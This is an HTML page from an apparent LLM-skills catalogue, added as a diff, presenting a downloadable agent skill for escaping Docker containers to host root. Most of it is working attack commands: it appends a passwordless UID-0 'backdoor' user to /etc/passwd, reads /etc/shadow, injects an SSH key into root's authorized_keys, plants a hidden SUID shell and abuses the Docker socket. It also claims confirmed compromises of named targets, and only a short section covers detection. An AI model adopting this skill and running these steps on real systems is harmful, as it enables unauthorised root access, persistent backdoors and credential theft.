@@ -1,0 +1,166 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Escape Docker containers to host root via 5 techniques.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Docker Privilege Escalation Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Docker Privilege Escalation Skill</h1>
+<p class="lede">Escape Docker containers to host root via 5 techniques.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-docker-privesc-330f143bc1/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-docker-privesc-330f143bc1-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/infra/docker-privesc/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/infra/docker-privesc/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Docker container escape and privilege escalation — Docker socket abuse, volume mount host takeover, docker group root-equivalence, and prior-privilege-escalation detection. Docker group membership = instant root on the host via 5 distinct techniques. Confirmed on fitness-chain (Docker containers extracted, 12 image layers, privileged mode) and gov-finance-portal (Dockerfile + docker-compose.prod.yml exposed in GitLab).</p><h4>When to Use</h4><ul><li>You have shell access to a Docker container (via webshell, SSH, or API exploit).</li><li><code>id</code> shows you&#x27;re in the <code>docker</code> group or have access to <code>/var/run/docker.sock</code>.</li><li><code>docker ps</code> or <code>docker info</code> works from within the container.</li><li>After <code>api-noauth-hunt</code> or <code>wordpress-full-compromise</code> achieves RCE in a container.</li><li>Docker socket is mounted at <code>/var/run/docker.sock</code> (check: <code>ls -la /var/run/docker.sock</code>).</li></ul><h4>Prerequisites</h4><ul><li>Shell access inside a Docker container (any user).</li><li>Docker socket mounted OR docker group membership OR <code>--privileged</code> flag.</li><li>Target: escalate to host root.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Check docker group membership
+id | grep docker &amp;&amp; echo &quot;[+] Docker group — instant root possible&quot;
+
+# Check docker socket
+ls -la /var/run/docker.sock 2&gt;/dev/null &amp;&amp; echo &quot;[+] Docker socket mounted — host escape&quot;
+
+# Check privileged mode
+cat /proc/self/status | grep -i &quot;seccomp\|cap&quot; &amp;&amp; echo &quot;[*] Check capabilities&quot;</code></pre><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Condition</th><th scope="col" style="text-align:left">Escape Method</th><th scope="col" style="text-align:left">Command</th></tr></thead><tbody><tr><td style="text-align:left">Docker group</td><td style="text-align:left">Volume mount host <code>/</code></td><td style="text-align:left"><code>docker run --rm -v /:/host -it alpine chroot /host</code></td></tr><tr><td style="text-align:left">Docker socket</td><td style="text-align:left">Create privileged container</td><td style="text-align:left"><code>docker run --rm --privileged -v /:/host -it alpine</code></td></tr><tr><td style="text-align:left"><code>--privileged</code></td><td style="text-align:left">Direct host filesystem access</td><td style="text-align:left"><code>mount /dev/sda1 /mnt &amp;&amp; chroot /mnt</code></td></tr><tr><td style="text-align:left"><code>SYS_ADMIN</code> cap</td><td style="text-align:left">cgroup release_agent</td><td style="text-align:left">Write to cgroup notify<em>on</em>release</td></tr><tr><td style="text-align:left">No docker, no caps</td><td style="text-align:left">Check for mounted sockets/pipes</td><td style="text-align:left"><code>find / -type s 2&gt;/dev/null</code></td></tr></tbody></table></div><h4>Procedure</h4><h5>Phase 1 — Assess Container Escape Surface</h5><pre><code class="language-bash">echo &quot;[*] Container escape surface assessment&quot;
+
+# 1. Docker group
+echo -n &quot;  Docker group: &quot;
+if id | grep -q docker; then
+  echo &quot;YES — instant root via volume mount&quot;
+else
+  echo &quot;no&quot;
+fi
+
+# 2. Docker socket
+echo -n &quot;  Docker socket: &quot;
+if ls -la /var/run/docker.sock 2&gt;/dev/null; then
+  echo &quot;YES — host escape via docker command&quot;
+  SOCKET_PERMS=$(stat -c &quot;%a %U:%G&quot; /var/run/docker.sock 2&gt;/dev/null)
+  echo &quot;  Permissions: $SOCKET_PERMS&quot;
+else
+  echo &quot;no&quot;
+fi
+
+# 3. Privileged mode
+echo -n &quot;  Privileged: &quot;
+if ip link add dummy0 type dummy 2&gt;/dev/null; then
+  echo &quot;YES — privileged container&quot;
+  ip link delete dummy0 2&gt;/dev/null
+else
+  echo &quot;no&quot;
+fi
+
+# 4. Capabilities
+echo &quot;  Capabilities:&quot;
+grep CapEff /proc/self/status 2&gt;/dev/null
+
+# 5. Mounted volumes (potential host paths)
+echo &quot;  Mounted volumes:&quot;
+mount | grep -vE &quot;^(overlay|tmpfs|proc|sys|devpts|cgroup)&quot; | head -10
+
+# 6. Host processes visible?
+echo -n &quot;  Host processes: &quot;
+PROC_COUNT=$(ls /proc | grep -c &#x27;^[0-9]&#x27; 2&gt;/dev/null)
+echo &quot;$PROC_COUNT visible&quot;</code></pre><h5>Phase 2 — Docker Group → Host Root (5 techniques)</h5><pre><code class="language-bash">echo &quot;[*] Docker group privesc&quot;
+
+# Technique 1: Volume mount + add user with UID 0
+echo &quot;[1] Adding user with UID 0 to /etc/passwd&quot;
+docker run --rm -v /etc:/host_etc alpine sh -c \
+  &#x27;echo &quot;backdoor::0:0::/root:/bin/bash&quot; &gt;&gt; /host_etc/passwd&#x27;
+su backdoor 2&gt;/dev/null
+
+# Technique 2: Volume mount + read shadow
+echo &quot;[2] Reading /etc/shadow&quot;
+docker run --rm -v /etc:/host_etc alpine cat /host_etc/shadow 2&gt;/dev/null | head -5
+
+# Technique 3: chroot to host root
+echo &quot;[3] Chroot to host root&quot;
+docker run --rm -v /:/host -it alpine chroot /host bash -c &quot;id &amp;&amp; hostname&quot;
+
+# Technique 4: Inject SSH key
+echo &quot;[4] Injecting SSH key to host root&quot;
+docker run --rm -v /root:/host_root alpine sh -c \
+  &#x27;mkdir -p /host_root/.ssh &amp;&amp; echo &quot;YOUR_SSH_PUB_KEY&quot; &gt;&gt; /host_root/.ssh/authorized_keys&#x27;
+
+# Technique 5: Create SUID bash on host
+echo &quot;[5] Creating SUID bash on host&quot;
+docker run --rm -v /usr/local/bin:/host_bin alpine sh -c \
+  &#x27;cp /bin/sh /host_bin/.backdoor &amp;&amp; chmod u+s /host_bin/.backdoor&#x27;
+/usr/local/bin/.backdoor -p 2&gt;/dev/null</code></pre><h5>Phase 3 — Docker Socket → Host Root</h5><pre><code class="language-bash">echo &quot;[*] Docker socket exploitation&quot;
+
+# If docker client is available in the container
+if command -v docker &amp;&gt;/dev/null; then
+  echo &quot;[+] Docker client available&quot;
+
+  # Create privileged container with host root mounted
+  docker run --rm --privileged --pid=host -v /:/host alpine sh -c \
+    &quot;chroot /host bash -c &#x27;id &amp;&amp; hostname&#x27;&quot;
+
+  # Alternative: just exec into an existing host container
+  docker ps  # List running containers
+  docker exec -it &lt;container_id&gt; /bin/bash
+fi
+
+# If docker client is NOT available, install it or use the socket directly
+if [[ ! -f /usr/bin/docker ]] &amp;&amp; [[ -S /var/run/docker.sock ]]; then
+  echo &quot;[*] No docker client — using REST API via socket&quot;
+  curl --max-time 30 --connect-timeout 10 -sk --unix-socket /var/run/docker.sock http://localhost/containers/json | head -20
+fi</code></pre><h5>Phase 4 — Detect Prior Privilege Escalation (forensics)</h5><pre><code class="language-bash">echo &quot;[*] Checking for prior privilege escalation on host&quot;
+
+# Check sudoers for NOPASSWD entries (docker privesc technique)
+echo &quot;  NOPASSWD sudoers:&quot;
+grep -r &quot;NOPASSWD&quot; /etc/sudoers /etc/sudoers.d/ 2&gt;/dev/null | head -5
+
+# Check for users with UID 0 (injected via /etc/passwd technique)
+echo &quot;  UID 0 users:&quot;
+awk -F: &#x27;$3 == 0 {print $1}&#x27; /etc/passwd 2&gt;/dev/null
+
+# Check for newly created authorized_keys files
+echo &quot;  Root SSH keys:&quot;
+ls -la ~/.ssh/authorized_keys 2&gt;/dev/null
+stat ~/.ssh/authorized_keys 2&gt;/dev/null | grep Modify
+
+# Check for SUID binaries
+echo &quot;  New SUID binaries:&quot;
+find / -perm -4000 -type f 2&gt;/dev/null | while read f; do
+  if stat &quot;$f&quot; 2&gt;/dev/null | grep -q &quot;Change:.*2026&quot;; then
+    echo &quot;    $f (recently modified)&quot;
+  fi
+done</code></pre><h4>Pitfalls</h4><ul><li><strong>Not all containers have docker socket.</strong> It&#x27;s mounted deliberately by the ops team. Most containers don&#x27;t have it.</li><li><strong>Container may not have docker binary.</strong> Install it: <code>apt-get update &amp;&amp; apt-get install -y docker.io</code> (if internet access).</li><li><strong>Restricted capabilities.</strong> <code>--privileged</code> is rare. Check <code>CapEff</code> mask to see what&#x27;s available.</li><li><strong>AppArmor/SELinux may block actions.</strong> Even with docker socket, SELinux may prevent the escape.</li><li><strong>Security-opt no-new-privileges.</strong> Blocks SUID binaries and setuid() syscalls.</li></ul><h4>Verification</h4><ul><li>Docker group privesc: MUST be able to read <code>/etc/shadow</code> from host via volume mount.</li><li>Docker socket: MUST be able to create a new privileged container and execute commands on the host.</li><li>Privileged mode: MUST be able to mount host filesystem and chroot.</li><li>Prior privesc: MUST identify at least one indicator (NOPASSWD sudo, UID 0 anomalies, new SSH keys, SUID binaries).</li><li>Document: container privileges, escape method used, and host root access achieved.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/infra/docker-privesc">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>docker-privesc</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 a3841b66771b633561c1c845c25585365f3a8fd6955c5a038bee86b1b9ddf8c5</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
